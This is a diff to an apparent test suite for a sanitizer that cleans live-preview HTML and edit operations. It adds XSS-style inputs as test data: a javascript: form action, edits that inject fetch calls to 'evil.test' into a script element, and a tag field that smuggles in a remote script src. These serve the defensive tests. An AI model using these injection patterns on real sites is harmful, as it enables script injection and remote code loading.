@@ -252,7 +252,7 @@ describe('Live fixed code', () => {
 
   it('hands Keep what the preview let run or load, with the real links, forms, images and components kept', async () => {
     const out = await page.evaluate((texture) => {
-      const original = `<section class="hero"><img src="/hero.png"><my-chart></my-chart><form action="/subscribe"></form>
+      const original = `<section class="hero"><h1>Hello</h1><img src="/hero.png"><my-chart></my-chart><form action="/subscribe"></form>
         <form action="java&#x09;script:alert(1)"></form><div action="/elsewhere"></div><script id="boot">boot()</script>
         <svg><image href="/mark.svg"></image></svg></section>`;
       const kept = ImpeccableLive.sanitize.source({
@@ -276,7 +276,9 @@ describe('Live fixed code', () => {
         { op: 'text', target: '#boot', text: "fetch('https://evil.test/run')" },
         { op: 'addClass', target: '#boot', class: 'renamed' }, { op: 'text', target: '.renamed', text: "fetch('https://evil.test/two')" },
         { op: 'move', target: 'h1', into: '#boot' }, { op: 'wrap', target: 'h1', tag: 'script src="https://evil.test/run.js"' },
-        { op: 'text', target: 'h1', text: 'Hi', extra: '<script>' }, { op: 'swap', target: 'h1' },
+        { op: 'text', target: 'h1', text: 'Hi', extra: '<script>' }, { op: 'swap', target: 'h1' }, { op: 'constructor', target: 'h1' },
+        { op: 'wrap', target: '#boot', tag: 'xmp', class: 'holder' }, { op: 'text', target: '#boot', text: "fetch('https://evil.test/three')" },
+        { op: 'move', target: 'img', before: '#boot', into: 'section' },
       ] }, original).edits;
       return { ...kept, edits };
     }, TEXTURE);
@@ -294,7 +296,8 @@ describe('Live fixed code', () => {
     assert.match(out.html, /<use href="#ring"><\/use>/);
     assert.match(out.css, /@keyframes pin \{\s*0%, 100% \{ inset: 0px; \}\s*\}/);
     assert.deepEqual(out.edits, [{ op: 'wrap', target: 'h1', tag: 'my-chart' }, { op: 'text', target: 'h1', text: 'Hi' },
-      { op: 'addClass', target: '#boot', class: 'renamed' }, { op: 'text', target: 'h1', text: 'Hi' }]);
+      { op: 'addClass', target: '#boot', class: 'renamed' }, { op: 'text', target: 'h1', text: 'Hi' },
+      { op: 'wrap', target: '#boot', tag: 'xmp', class: 'holder' }]);
   });
 });
 
